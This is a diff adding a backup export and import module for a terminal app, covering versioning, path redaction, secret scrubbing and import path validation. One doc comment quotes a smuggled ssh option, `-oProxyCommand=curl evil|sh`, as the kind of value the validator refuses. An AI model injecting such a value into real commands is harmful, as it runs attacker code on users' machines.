@@ -1,0 +1,1862 @@
+//! Settings + DB snapshot export/import.
+//!
+//! Format is a single JSON envelope with two top-level versions:
+//!   - `shibaterm_export_version`: the *envelope* schema. Bumped only when the
+//!     envelope shape itself changes (field added/removed, semantics changed).
+//!   - `db.schema_version`: a copy of `db::schema::SCHEMA_VERSION` at
+//!     export time. Lets a future import refuse a payload built against a *newer*
+//!     DB schema without trying to guess what columns to drop.
+//!
+//! Two import modes:
+//!   - `merge` — insert/upsert each row, generating *new* PKs so an existing
+//!     install isn't touched beyond having the imported rows added. Project rows
+//!     deduplicate by `path` (the table's UNIQUE key); favourites by `project_id`;
+//!     sessions by `external_id` when present (otherwise inserted fresh); supporting
+//!     terminals by `(session_id, pty_key)`.
+//!   - `replace` — truncate all user data then bulk-insert with caller-supplied
+//!     PKs preserved, so the imported snapshot lands byte-for-byte the same as
+//!     it left. Reserved for the explicit "wipe and restore" workflow; the
+//!     frontend gates this behind a double confirm.
+//!
+//! Path redaction (opt-in) replaces `/Users/<name>/...` and `/home/<name>/...`
+//! prefixes with `~/...` in `Project.path` and `Session.cwd`. Off by default so
+//! true backups stay roundtrippable; the SettingsPanel checkbox flips it on for
+//! bug-report attachments.
+//!
+//! Shiba notes: this file is `src/backup/mod.shiba`, so its items are reached
+//! as `pkg::backup::<item>` (the `discovery` precedent for a file that is its
+//! own module root).
+use std::collections::{Map, Set}
+use std::fs
+use std::json::{Object, Value}
+use std::path::{Component, Path}
+use std::time::{DateTime, SystemTime}
+
+use pkg::base::paths::resolved_home
+use pkg::base::remote::validate_host
+use pkg::base::types::{Project, Session, SessionStatus, SupportingTerminal}
+use pkg::config::loader::Config
+use pkg::db::presets::{NewSessionPreset, PRESET_LIMIT_PER_SCOPE, PRESET_PROMPT_LEN_LIMIT, SCOPE_FANOUT, SCOPE_NEW, SessionPreset, signature}
+use pkg::db::projects::row_to_project
+use pkg::db::prompt_templates::{PROMPT_TEMPLATE_LIMIT, PromptTemplate, TEMPLATE_BODY_LEN_LIMIT, TEMPLATE_NAME_LEN_LIMIT}
+use pkg::db::r#import::{IMPORTED_TOKEN_LIMIT, clamp_future}
+use pkg::db::schema::query_all
+use pkg::db::schema::{Database, SCHEMA_VERSION, chrono_rfc3339, db_err}
+use pkg::db::sessions::{SESSION_COLUMNS, parse_db_timestamp, row_to_session, status_str}
+use pkg::db::tags::{format_tags, parse_tags}
+use pkg::redact::redact::redact_secrets
+
+/// Bumped only when the envelope shape itself changes incompatibly.
+/// The DB schema version travels separately in `DbExport.schema_version`.
+///
+/// 2: `SupportingTerminal.pty_key` is emitted under its own name instead of
+/// the legacy `tmux_window`. A `#[json(alias)]` keeps version-1 envelopes
+/// readable; the bump is what makes an *older* build refuse this one with the
+/// "written by a newer version" message rather than a missing-field error.
+///
+/// 3: `db.usage_history` carries the per-model ledger, usage samples, session
+/// events and delete tombstones. A version-2 envelope has none, and imports
+/// through the legacy path (ledger reseeded from `sessions.model`).
+pub const EXPORT_VERSION: i64 = 3
+
+/// The user-data collections that make up a consistent backup snapshot, in
+/// the order `build_envelope` consumes them:
+/// `(projects, favorites, sessions, supporting_terminals, usage_history)`.
+pub type BackupSnapshot = (
+    Vec<Project>,
+    Vec<i64>,
+    Vec<Session>,
+    Vec<SupportingTerminal>,
+    UsageHistory,
+)
+
+#[derive(Debug, Clone, Serialize)]
+pub struct ExportEnvelope {
+    pub shibaterm_export_version: i64
+    pub exported_at: String
+    pub config: Config
+    pub db: DbExport
+}
+
+/// `Deserialize` for the envelope, field by field. The `config` member is
+/// rebuilt by the loader's own TOML reader (the only `Config` parser that
+/// exists): its TOML text is written to a scratch file and read back
+/// through `Config::load_from`, accepting the loader's defaults and
+/// warnings behaviour exactly as a hand-edited `config.toml` would.
+///
+/// Not `#[derive(Deserialize)]`: `Config` has no `Deserialize` impl
+/// (the loader hand-builds it), so the derive cannot name the field. The
+/// wire shape is still field order = struct order on the way out.
+impl std::json::Deserialize for ExportEnvelope {
+    fn from_json(value: &Value) -> Result<Self, std::json::JsonError> {
+        let mut config = Config::default()
+        if let Some(config_value) = std::json::member_opt(value, "config", &[]) {
+            config = config_from_json_value(config_value)?
+        }
+        let version = std::json::require_field(value, "shibaterm_export_version", &[])?
+        let exported_at: String = std::json::require_field(value, "exported_at", &[])?
+        let db = std::json::require_field(value, "db", &[])?
+        Ok(
+            ExportEnvelope {
+                shibaterm_export_version: version,
+                exported_at,
+                config,
+                db,
+            },
+        )
+    }
+}
+
+/// Rebuild a `Config` from its JSON object member of an envelope. Goes through
+/// the loader's TOML spelling (its `Serialize` emits exactly the `config.toml`
+/// shape — see `loader.shiba` module docs) and its real `load_from` reader, so
+/// envelope configs parse with the same defaults, tolerance, and error
+/// behaviour as the file on disk. An absent or non-object member reads as the
+/// default config.
+fn config_from_json_value(value: &Value) -> Result<Config, std::json::JsonError> {
+    match value.as_object() {
+        None => Ok(Config::default())
+        Some(obj) => {
+            if obj.is_empty() {
+                return Ok(Config::default())
+            }
+            let text = toml::to_string_json(value, false, false).map_err(
+                fn(e) { std::json::JsonError::of(&e.render()) },
+            )?
+            let dir = fs::TempDir::new().map_err(fn(e) { std::json::JsonError::of(&e.message()) })?
+            let path = dir.path().join("config.toml")
+            fs::write(&path, &text).map_err(fn(e) { std::json::JsonError::of(&e.message()) })?
+            match Config::load_from(&path) {
+                Ok(cfg) => Ok(cfg)
+                Err(e) => Err(std::json::JsonError::of(&format("{e}")))
+            }
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct DbExport {
+    pub schema_version: i64
+    pub projects: Vec<Project>
+    pub favorites: Vec<i64>
+    pub sessions: Vec<Session>
+    pub supporting_terminals: Vec<SupportingTerminal>
+    /// `None` only for an envelope written before version 3. Distinct from an
+    /// empty history: `None` means "unknown, reconstruct what can be",
+    /// `Some(empty)` means "there was none".
+    #[json(default, skip_if_none)]
+    pub usage_history: Option<UsageHistory>
+    /// `None` when there are none, so such envelopes are unchanged.
+    #[json(default, skip_if_none)]
+    pub prompt_templates: Option<Vec<PromptTemplate>>
+    #[json(default, skip_if_none)]
+    pub session_presets: Option<Vec<SessionPreset>>
+}
+
+/// Per-session rows that `ON DELETE CASCADE` takes with a replace import's
+/// truncate, plus the delete tombstones. Without them a restore keeps the flat
+/// token totals but prices them at nothing, and resurrects every session the
+/// user deleted on the next discovery scan.
+#[derive(Debug, Clone, Default, PartialEq, Serialize, Deserialize)]
+pub struct UsageHistory {
+    #[json(default)]
+    pub model_usage: Vec<ModelUsageRow>
+    #[json(default)]
+    pub usage_samples: Vec<UsageSampleRow>
+    #[json(default)]
+    pub session_events: Vec<SessionEventRow>
+    #[json(default)]
+    pub deleted_external_ids: Vec<Tombstone>
+    /// The per-response dedupe ledger. Absent in an envelope written before
+    /// it was exported; a restored session then re-banks a rescan of its
+    /// transcript, which is the pre-fix behaviour, not a wrong one.
+    #[json(default)]
+    pub response_usage: Vec<ResponseUsageRow>
+    #[json(default)]
+    pub session_extras: Vec<SessionExtraRow>
+}
+
+/// Session columns the `Session` wire type does not carry.
+#[derive(Debug, Clone, Default, PartialEq, Serialize, Deserialize)]
+pub struct SessionExtraRow {
+    pub session_id: i64
+    pub title_is_user_set: i64
+    pub reported_cost_cents: i64
+}
+
+/// One `response_usage` row.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct ResponseUsageRow {
+    pub message_id: String
+    pub session_id: i64
+    #[json(default)]
+    pub ts: Option<i64>
+    #[json(default)]
+    pub model: Option<String>
+    pub input: i64
+    pub output: i64
+    pub cached: i64
+    pub cache_write: i64
+    #[json(default)]
+    pub cache_write_1h: i64
+}
+
+/// One `session_model_usage` row.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct ModelUsageRow {
+    pub session_id: i64
+    pub model: String
+    pub input: i64
+    pub output: i64
+    pub cached: i64
+    pub cache_write: i64
+    /// Absent in an envelope written before the two cache-write products
+    /// were split; read as zero, which is the 5-minute product the older
+    /// envelope already valued those tokens at.
+    #[json(default)]
+    pub cache_write_1h: i64
+}
+
+/// One `session_usage_samples` row; `model` is `''` for unattributed usage.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct UsageSampleRow {
+    pub session_id: i64
+    pub bucket_start: i64
+    pub model: String
+    pub tokens: i64
+    pub input: i64
+    pub output: i64
+    pub cached: i64
+    pub cache_write: i64
+    #[json(default)]
+    pub cache_write_1h: i64
+}
+
+/// One `session_events` row. The id is not carried: insertion order is.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct SessionEventRow {
+    pub session_id: i64
+    pub kind: String
+    #[json(default)]
+    pub detail: Option<String>
+    pub at: String
+}
+
+/// One `deleted_external_ids` row.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct Tombstone {
+    pub external_id: String
+    pub deleted_at: String
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct ImportSummary {
+    #[json(default)]
+    pub projects_added: usize
+    #[json(default)]
+    pub favorites_added: usize
+    #[json(default)]
+    pub sessions_added: usize
+    #[json(default)]
+    pub supporting_terminals_added: usize
+    #[json(default)]
+    pub mode_used: String
+    /// Where a Replace import wrote the pre-import snapshot of the local
+    /// install, so the user can restore it. `None` for Merge (which writes
+    /// nothing) or when the snapshot could not be written — an import must not
+    /// be refused over a failed backup, but the absence has to be visible.
+    #[json(default)]
+    pub pre_import_backup: Option<String>
+}
+
+/// Ceiling no real session's token counter could reach — defangs a value at or
+/// near `i64::MAX` (saturated by a hostile or corrupt exporter), which would
+/// otherwise pin every rollup that sums it at that same number forever. The value that
+/// `db::import` owns.
+pub const PLAUSIBLE_TOKEN_LIMIT: i64 = 1_000_000_000
+
+/// Reject an envelope this build is too old to import safely. Forward-compat
+/// only: a newer *envelope shape* (`shibaterm_export_version`) OR a newer *DB
+/// schema* (`db.schema_version`) must be refused rather than partially imported,
+/// because either can carry fields/columns this build has no mapping for. On
+/// rejection returns the human-readable reason; the caller wraps it in
+/// `ShibatermError::BackupFormat`.
+pub fn check_import_compatibility(env: &ExportEnvelope) -> Result<(), String> {
+    if env.shibaterm_export_version > EXPORT_VERSION {
+        return Err(
+            format(
+                "this build only supports export envelopes up to version {EXPORT_VERSION}; got {}",
+                env.shibaterm_export_version,
+            ),
+        )
+    }
+    if env.db.schema_version > SCHEMA_VERSION {
+        return Err(
+            format(
+                "this build only supports DB schema versions up to {SCHEMA_VERSION}; got {}",
+                env.db.schema_version,
+            ),
+        )
+    }
+    Ok(())
+}
+
+/// Replace every `/Users/<name>` / `/home/<name>` prefix with `~`, so a home
+/// path is scrubbed whether it leads a field (`Project.path`) or sits inside
+/// free text (`Session.pending_approval`, a session title). Idempotent:
+/// already-redacted paths pass through unchanged.
+pub fn redact_home(text: &str) -> String {
+    let own = redact_own_home(text)
+    let mut out = String::new()
+    let mut rest = own.as_str()
+    loop {
+        // The earliest of the two prefixes in the remaining text.
+        let bytes = rest.as_bytes()
+        let mut best_idx: Option<usize> = None
+        let mut best_len: usize = 0
+        let mut i: usize = 0
+        while i < bytes.len() {
+            let matched = if bytes[i..].starts_with(b"/Users/") {
+                Some(7)
+            } else if bytes[i..].starts_with(b"/home/") {
+                Some(6)
+            } else {
+                None
+            }
+            match matched {
+                Some(len) => {
+                    best_idx = Some(i)
+                    best_len = len
+                    break
+                }
+                None => i += 1
+            }
+        }
+        let Some(idx) = best_idx else {
+            break
+        }
+        out.push_str(&rest[..idx])
+        let after_prefix = &rest[idx + best_len..]
+        // The username runs to the next `/` or the end of the string.
+        let user_end = after_prefix.find('/').unwrap_or_else(fn() { after_prefix.len() })
+        // `/Users/Shared` is nobody's home: `~` would import as a wrong path.
+        if best_len == 7 && &after_prefix[..user_end] == "Shared" {
+            out.push_str(&rest[idx..idx + best_len + user_end])
+        } else {
+            out.push('~')
+        }
+        rest = &after_prefix[user_end..]
+    }
+    out.push_str(rest)
+    out
+}
+
+/// The running user's home -> `~`, wherever it lives; import expands to it.
+fn redact_own_home(text: &str) -> String {
+    let Some(path) = resolved_home() else {
+        return String::from(text)
+    }
+    let full = path.to_string_lossy()
+    let home = full.trim_end_matches('/')
+    if home.is_empty() {
+        return String::from(text)
+    }
+    let mut out = String::new()
+    let mut rest = text
+    while let Some(i) = rest.find(home) {
+        let end = i + home.len()
+        // `/h/al` must not match inside `/h/alice`.
+        let whole = match rest.as_bytes().get(end) {
+            None => true
+            Some(c) => !(c.is_ascii_alphanumeric() || *c == b'_' || *c == b'-' || *c == b'.')
+        }
+        out.push_str(&rest[..i])
+        if whole {
+            out.push('~')
+        } else {
+            out.push_str(home)
+        }
+        rest = &rest[end..]
+    }
+    out.push_str(rest)
+    out
+}
+
+/// Roots an imported envelope must not name as a project path or session cwd.
+///
+/// Deliberately short: `/usr` and `/var` are omitted because people really do
+/// work under `/usr/local` and `/var/www`, and refusing a legitimate import
+/// is worse than the thing being defended against — a mistaken or
+/// mischievous cwd, not code execution.
+///
+/// Matched case-insensitively (see `normalize_import_path`): APFS is
+/// case-insensitive by default, so `/Etc` names the same directory as `/etc`
+/// and must be refused too. The filesystem root and directories above home
+/// are rejected separately, since neither is a fixed string.
+pub const NON_PROJECT_ROOTS: &[&str] = &[
+    "/etc",
+    "/dev",
+    "/proc",
+    "/sys",
+    "/bin",
+    "/sbin",
+    "/System",
+    "/private/etc",
+]
+
+/// Normalise and validate one filesystem path arriving from an import envelope.
+///
+/// `Project.path`/`Session.cwd` later become the working directory for a
+/// spawned AI tool — not code execution (a cwd is a directory), but a
+/// shared config file could silently launch an agent somewhere the
+/// recipient never chose.
+///
+/// Three rules, in order:
+///
+/// 1. A leading `~` expands to the running user's home — the inverse of
+///    `redact_home`, and what makes a redacted backup importable at all.
+/// 2. `..` segments are rejected before anything resolves them, and the
+///    result must be absolute.
+/// 3. `NON_PROJECT_ROOTS` are rejected.
+///
+/// Returns the normalised path, or the reason it was refused.
+pub fn normalize_import_path(raw: &str, subject: &str) -> Result<String, String> {
+    let trimmed_str = raw.trim()
+    if trimmed_str.is_empty() {
+        return Err(format("{subject} is empty"))
+    }
+    let trimmed = trimmed_str.to_string()
+    let expanded = if trimmed == "~" || trimmed.starts_with("~/") {
+        let Some(home_path) = resolved_home() else {
+            return Err(format("{subject} is home-relative but this user has no home dir"))
+        }
+        let home = home_path.to_string_lossy()
+        let rest = trimmed.trim_start_matches('~').trim_start_matches('/')
+        if rest.is_empty() {
+            home
+        } else {
+            format("{home}/{rest}")
+        }
+    } else {
+        trimmed.clone()
+    }
+    let path = Path::new(&expanded)
+    let mut has_parent = false
+    let mut has_non_root = false
+    for component in path.component_list() {
+        match component {
+            Component::ParentDir => has_parent = true
+            Component::RootDir => {}
+            _ => has_non_root = true
+        }
+    }
+    if has_parent {
+        return Err(format("{subject} must not contain `..` segments: {expanded}"))
+    }
+    if !path.is_absolute() {
+        return Err(format("{subject} must be an absolute path: {expanded}"))
+    }
+    // Component equality: `//`, `/.` and `/./` are the root too, and a literal
+    // string compare let them through as a project path.
+    if !has_non_root {
+        return Err(format("{subject} must not be the filesystem root"))
+    }
+    // A directory above home, and anything under ~/.ssh, are not a project — same reasoning as NON_PROJECT_ROOTS, just
+    // rooted at a path only known at runtime rather than a fixed string.
+    //
+    // Every rule is checked against *case-folded* forms — APFS is
+    // case-insensitive, so `~/.SSH` names the same directory as `~/.ssh` — and
+    // against the resolved path when it exists, so an alias like
+    // `/Volumes/Macintosh HD` (a symlink to `/`) cannot smuggle a refused root
+    // past a check that only sees the literal spelling.
+    let mut candidates: Vec<String> = Vec::new()
+    candidates.push(expanded.to_ascii_lowercase())
+    if let Some(resolved) = resolved_ancestor_candidate(&expanded) {
+        candidates.push(resolved)
+    }
+    let mut homes: Vec<String> = Vec::new()
+    if let Some(h) = resolved_home() {
+        homes.push(h.to_string_lossy().to_ascii_lowercase())
+        if let Ok(r) = fs::canonicalize(&h) {
+            homes.push(r.to_string_lossy().to_ascii_lowercase())
+        }
+    }
+    for cand in candidates.iter() {
+        if path_components(cand).is_empty() {
+            return Err(format("{subject} must not be the filesystem root"))
+        }
+        for home in homes.iter() {
+            if path_components(cand) != path_components(home) && path_starts_with(home, cand) {
+                return Err(format("{subject} must not contain the home directory: {expanded}"))
+            }
+            let ssh = format("{home}/.ssh")
+            if path_starts_with(cand, &ssh) {
+                return Err(
+                    format(
+                        "{subject} is inside ~/.ssh, which is not a place a project can live: {expanded}",
+                    ),
+                )
+            }
+        }
+        // Compare by component prefix, not a string prefix: the latter would
+        // reject `/etcetera` along with `/etc`.
+        for root in NON_PROJECT_ROOTS.iter() {
+            let folded_root = root.to_ascii_lowercase()
+            if path_starts_with(cand, &folded_root) {
+                return Err(
+                    format(
+                        "{subject} is inside {root}, which is not a place a project can live: {expanded}",
+                    ),
+                )
+            }
+        }
+    }
+    Ok(expanded)
+}
+
+/// `expanded` with its longest existing ancestor canonicalized and the
+/// remaining (not-yet-existing) components re-appended. Plain
+/// `canonicalize(expanded)` resolves nothing when the leaf does not
+/// exist, so a nonexistent leaf under a symlinked directory (or a
+/// symlinked `$HOME` spelled by its real path) slipped the checks in
+/// `normalize_import_path`; resolving the deepest existing prefix
+/// closes both. `None` when no prefix exists at all.
+fn resolved_ancestor_candidate(expanded: &str) -> Option<String> {
+    let comps = path_components(expanded)
+    let mut prefix = String::new()
+    let mut resolved_text: Option<String> = None
+    let mut resolved_len = 0usize
+    for (i, comp) in comps.iter().enumerate() {
+        if prefix.is_empty() {
+            prefix = format("/{comp}")
+        } else {
+            prefix = format("{prefix}/{comp}")
+        }
+        if let Ok(r) = fs::canonicalize(&prefix) {
+            resolved_text = Some(format("{}", r.to_string_lossy()))
+            resolved_len = i + 1
+        }
+    }
+    let base = resolved_text?
+    let mut cand = base
+    for comp in comps.into_iter().skip(resolved_len) {
+        cand = format("{cand}/{comp}")
+    }
+    Some(cand.to_ascii_lowercase())
+}
+
+/// The `Normal` (and `..`) components of `text`, in order, skipping the root,
+/// `.` and prefix components. Input is expected already case-folded by the
+/// caller.
+fn path_components(text: &str) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new()
+    for component in Path::new(text).component_list() {
+        match component {
+            Component::Normal(name) => out.push(name.to_string())
+            Component::ParentDir => out.push("..".to_string())
+            _ => {}
+        }
+    }
+    out
+}
+
+/// Component-prefix test on two already-lowercased paths. Component-wise, so
+/// redundant separators and `.` segments (`//etc/x`, `/./etc/x`, `~/.ssh`
+/// spelled with a `./`) cannot slip a refused root past the check when the leaf
+/// does not exist for `canonicalize` to resolve.
+fn path_starts_with(candidate: &str, base: &str) -> bool {
+    let cand = path_components(candidate)
+    let prefix = path_components(base)
+    if prefix.len() > cand.len() {
+        return false
+    }
+    for (i, item) in prefix.iter().enumerate() {
+        if cand[i] != *item {
+            return false
+        }
+    }
+    true
+}
+
+/// Normalise every filesystem path in an envelope, refusing the import
+/// outright if any is unusable. Must run before `apply_envelope`.
+///
+/// Refuses the whole envelope rather than skipping offending rows: sessions
+/// carry a `project_id`, so a dropped project silently orphans its
+/// sessions, and the import is already all-or-nothing at the transaction level.
+///
+/// Also validates each session's `remote_host` against
+/// `base::remote::validate_host`: an imported row reaches every git call site
+/// and the resume command unchanged, and a token like
+/// `-oProxyCommand=curl evil|sh` in the field would end up as an `ssh`
+/// argv. The runtime validators already refuse it there — belt-and-braces
+/// at the import boundary is what keeps a malformed value from ever
+/// landing in the row.
+pub fn sanitize_import_paths(env: &mut ExportEnvelope) -> Result<(), String> {
+    for i in 0..env.db.projects.len() {
+        let normalized = normalize_import_path(&env.db.projects[i].path.clone(), "project path")?
+        env.db.projects[i].path = normalized
+    }
+    for j in 0..env.db.sessions.len() {
+        let normalized = normalize_import_path(
+            &env.db.sessions[j].cwd.clone(),
+            "session working directory",
+        )?
+        env.db.sessions[j].cwd = normalized
+    }
+    for s in env.db.sessions.iter() {
+        if let Some(host) = &s.remote_host {
+            validate_host(host).map_err(
+                fn(reason) {
+                    format(
+                        "session remote_host {} is not a valid ssh host: {reason}",
+                        debug_str(host),
+                    )
+                },
+            )?
+        }
+    }
+    // Presets have no dependants: an unusable one is dropped, not fatal.
+    if let Some(presets) = &env.db.session_presets {
+        let mut kept: Vec<SessionPreset> = Vec::new()
+        for p in presets.iter() {
+            let Ok(path) = normalize_import_path(&p.path, "preset path") else {
+                continue
+            }
+            if let Some(host) = &p.remote_host {
+                if validate_host(host).is_err() {
+                    continue
+                }
+            }
+            let mut preset = p.clone()
+            preset.path = path
+            kept.push(preset)
+        }
+        env.db.session_presets = Some(kept)
+    }
+    Ok(())
+}
+
+/// The distinct project directories an envelope would import, in envelope
+/// order. Shown in the import confirmation so the user approves the
+/// *directories* an agent may later be launched in, not just a row count.
+pub fn distinct_project_paths(env: &ExportEnvelope) -> Vec<String> {
+    let mut seen: Set<String> = Set::new()
+    let mut out: Vec<String> = Vec::new()
+    for p in env.db.projects.iter() {
+        if seen.insert(p.path.clone()) {
+            out.push(p.path.clone())
+        }
+    }
+    if let Some(presets) = &env.db.session_presets {
+        for p in presets.iter() {
+            if seen.insert(p.path.clone()) {
+                out.push(p.path.clone())
+            }
+        }
+    }
+    out
+}
+
+/// One string through the "for sharing" scrub: the home prefix first, then
+/// credential shapes, so `…/Users/x/token=…` loses both halves.
+fn scrub_text(s: &str) -> String {
+    redact_secrets(&redact_home(s))
+}
+
+/// Envelope keys whose values must survive the for-sharing scrub verbatim.
+///
+/// The scrub walks *every* string and redacts it, so this list — not a list of
+/// the fields to redact — is the only thing to edit when the envelope gains a
+/// field. A new field is redacted by default; it belongs here only when its
+/// value is an id or a timestamp a reader needs intact. Ids are JSON numbers
+/// and survive without being named; timestamps are the case that needs naming
+/// (`exported_at` must stay a valid RFC-3339 string, as every other `*_at`).
+pub const REDACT_EXEMPT_KEYS: &[&str] = &["at"]
+
+/// Suffix marking a timestamp key, exempt alongside `REDACT_EXEMPT_KEYS`.
+pub const REDACT_EXEMPT_SUFFIX: &str = "_at"
+
+/// Whether `key`'s value must survive the for-sharing scrub unredacted.
+pub fn is_redact_exempt(key: &str) -> bool {
+    REDACT_EXEMPT_KEYS.contains(&key) || key.ends_with(REDACT_EXEMPT_SUFFIX)
+}
+
+/// Replace every string in a serialized envelope with its scrubbed form.
+///
+/// The allowlist is inverted on purpose: everything is redacted and only
+/// `is_redact_exempt` keys are skipped, so a field added later cannot leak
+/// by being absent from a hand-maintained list.
+pub fn scrub_serialized_strings(value: &mut Value) {
+    match value {
+        Value::String(s) => {
+            let scrubbed = scrub_text(s)
+            *s = scrubbed
+        }
+        Value::Array(items) => {
+            for item in items.iter_mut() {
+                scrub_serialized_strings(item)
+            }
+        }
+        Value::Object(fields) => {
+            let keys: Vec<String> = fields.keys().map(fn(k) { k.clone() }).collect()
+            for key in keys.iter() {
+                if is_redact_exempt(key) {
+                    continue
+                }
+                if let Some(child) = fields.get_mut(key) {
+                    scrub_serialized_strings(child)
+                }
+            }
+        }
+        _ => {}
+    }
+}
+
+fn debug_str(s: &str) -> String {
+    let mut out = String::from("\"")
+    for c in s.chars() {
+        match c {
+            '"' => out.push_str("\\\"")
+            '\\' => out.push_str("\\\\")
+            '\n' => out.push_str("\\n")
+            '\r' => out.push_str("\\r")
+            '\t' => out.push_str("\\t")
+            _ => {
+                if c == '\'' {
+                    out.push(c)
+                } else {
+                    for escaped in c.escape_debug() {
+                        out.push(escaped)
+                    }
+                }
+            }
+        }
+    }
+    out.push('"')
+    out
+}
+
+/// Build the in-memory envelope. Pure: callers serialize to JSON.
+///
+/// `redact_for_sharing` inverts to an allowlist: the serialized envelope is
+/// walked and every string scrubbed (home prefix via `redact_home`, then
+/// credential shapes), so a field added later cannot leak by being absent from
+/// a hand-maintained list.
+pub fn build_envelope(db: &Database, config: &Config, redact_for_sharing: bool) -> Result<
+    ExportEnvelope,
+    sqlite::Error,
+> {
+    // ONE call = ONE pooled connection = ONE transaction snapshot for all
+    // reads, so a concurrent write between them can't produce an
+    // FK-inconsistent backup. See `dump_all_for_backup`.
+    let snapshot = dump_all_for_backup(db)?
+    let (projects, favorites, sessions, supporting_terminals, usage_history) = snapshot
+    let templates = db.list_prompt_templates()?
+    let mut presets = db.list_session_presets(SCOPE_NEW)?
+    for p in db.list_session_presets(SCOPE_FANOUT)? {
+        presets.push(p)
+    }
+    let now = DateTime::from_system_time_utc(SystemTime::now())
+    let mut envelope = ExportEnvelope {
+        shibaterm_export_version: EXPORT_VERSION,
+        exported_at: chrono_rfc3339(&now),
+        config: config.clone(),
+        db: DbExport {
+            schema_version: SCHEMA_VERSION,
+            projects,
+            favorites,
+            sessions,
+            supporting_terminals,
+            usage_history: Some(usage_history),
+            prompt_templates: if templates.is_empty() {
+                None
+            } else {
+                Some(templates)
+            },
+            session_presets: if presets.is_empty() {
+                None
+            } else {
+                Some(presets)
+            },
+        },
+    }
+    if redact_for_sharing {
+        // Patterns quote the shapes, or values, the user wants hidden.
+        envelope.config.redaction = None
+        // Allowlist, not a hand-written field list: serialize and scrub *every*
+        // string, so a field added later cannot leak by omission. Ids are JSON
+        // numbers and survive by construction; the keys in
+        // `REDACT_EXEMPT_KEYS` (timestamps) are skipped so the envelope still
+        // carries a valid `exported_at`.
+        let mut value = envelope.to_json()
+        scrub_serialized_strings(&mut value)
+        envelope = ExportEnvelope::from_json(&value).map_err(fn(e) { db_err(e.message()) })?
+    }
+    Ok(envelope)
+}
+
+/// Every column an import restores, in bind order. Both modes build their
+/// INSERT from this one list, so a column carried by one is carried by the
+/// other — an import that omits a column is data silently dropped, and some
+/// (token counters, git base commit) can't be recomputed.
+///
+/// Excluded deliberately, each handled on its own: `id` (replace preserves
+/// the envelope's, merge generates a fresh one), `auto_accept` (force-cleared
+/// — the badge records how a *running* process was spawned, and an imported
+/// row has no process), and `parent_session_id` (a second pass after every
+/// row exists, since it's an FK to `sessions(id)`).
+///
+/// `transcript_missing` is deliberately absent, alongside `id`, `auto_accept`
+/// and `parent_session_id`: it records whether *this* machine's disk still
+/// holds the transcript, so a value carried in from another machine's backup
+/// would assert something about a filesystem the envelope never saw. The next
+/// clean scan of the owning source establishes it here.
+///
+/// `pending_approval` is absent too: it describes a dialog on a live
+/// process's screen, and an imported row has no process.
+pub const IMPORTED_SESSION_COLUMNS: &[&str] = &[
+    "project_id",
+    "tool",
+    "pane_id",
+    "pid",
+    "cwd",
+    "bg_color",
+    "started_at",
+    "ended_at",
+    "status",
+    "external_id",
+    "title",
+    "exit_code",
+    "tab_position",
+    "input_tokens",
+    "output_tokens",
+    "cached_tokens",
+    "cache_write_tokens",
+    "subagent_tokens",
+    "model",
+    "git_branch",
+    "git_head_start",
+    "remote_host",
+    "fan_out_group",
+    "tags",
+]
+
+/// One imported session's values for `IMPORTED_SESSION_COLUMNS`, in the
+/// same order. `project_id` is a parameter rather than read from `s`: merge
+/// remaps it through the deduped-project map, replace keeps the envelope's.
+fn imported_session_values(s: &Session, project_id: i64) -> Vec<sqlite::Value> {
+    vec![
+        sqlite::Value::Integer(project_id),
+        sqlite::Value::Text(s.tool.as_str().to_string()),
+        opt_int(s.pane_id.map(fn(v) { v as i64 })),
+        opt_int(s.pid.map(fn(v) { v as i64 })),
+        sqlite::Value::Text(s.cwd.clone()),
+        opt_text(s.bg_color.clone()),
+        sqlite::Value::Text(chrono_rfc3339(&s.started_at)),
+        opt_text(s.ended_at.clone().map(fn(d) { chrono_rfc3339(&d) })),
+        sqlite::Value::Text(status_str(&s.status).to_string()),
+        opt_text(s.external_id.clone()),
+        opt_text(s.title.clone()),
+        opt_int(s.exit_code.map(fn(v) { v as i64 })),
+        opt_int(s.tab_position.map(fn(v) { v as i64 })),
+        sqlite::Value::Integer(s.input_tokens),
+        sqlite::Value::Integer(s.output_tokens),
+        sqlite::Value::Integer(s.cached_tokens),
+        sqlite::Value::Integer(s.cache_write_tokens),
+        sqlite::Value::Integer(s.subagent_tokens),
+        opt_text(s.model.clone()),
+        opt_text(s.git_branch.clone()),
+        opt_text(s.git_head_start.clone()),
+        opt_text(s.remote_host.clone()),
+        opt_text(s.fan_out_group.clone()),
+        // Re-normalised on the way in: an envelope's column was written by
+        // whatever build exported it, and the comma matching is only exact
+        // over canonical values.
+        opt_text(format_tags(&parse_tags(s.tags.as_deref()))),
+    ]
+}
+
+fn opt_int(v: Option<i64>) -> sqlite::Value {
+    match v {
+        Some(x) => sqlite::Value::Integer(x)
+        None => sqlite::Value::Null
+    }
+}
+
+fn opt_text(v: Option<String>) -> sqlite::Value {
+    match v {
+        Some(s) => sqlite::Value::Text(s)
+        None => sqlite::Value::Null
+    }
+}
+
+fn opt_bool_text(v: Option<i64>, present: bool) -> sqlite::Value {
+    if present {
+        match v {
+            Some(x) => sqlite::Value::Integer(x)
+            None => sqlite::Value::Null
+        }
+    } else {
+        sqlite::Value::Null
+    }
+}
+
+/// `?1, ?2, …` for `n` placeholders, offset by `from` (1-based).
+fn placeholders(n: usize, from: usize) -> String {
+    let mut parts: Vec<String> = Vec::new()
+    let mut i = from
+    while i < from + n {
+        parts.push(format("?{i}"))
+        i += 1
+    }
+    parts.join(", ")
+}
+
+/// Clamp one imported token counter into `[0, PLAUSIBLE_TOKEN_LIMIT]`. A
+/// negative count is not a thing any provider emits; treating it as the floor
+/// keeps a corrupt record from subtracting from a running total.
+fn clamp_imported_tokens(n: i64) -> i64 {
+    if n < 0 {
+        0
+    } else if n > PLAUSIBLE_TOKEN_LIMIT {
+        PLAUSIBLE_TOKEN_LIMIT
+    } else {
+        n
+    }
+}
+
+/// Strip control characters from free text an envelope supplies for display —
+/// title and model both reach the tab strip and cost breakdown verbatim, and
+/// neither can carry an escape sequence or otherwise be trusted.
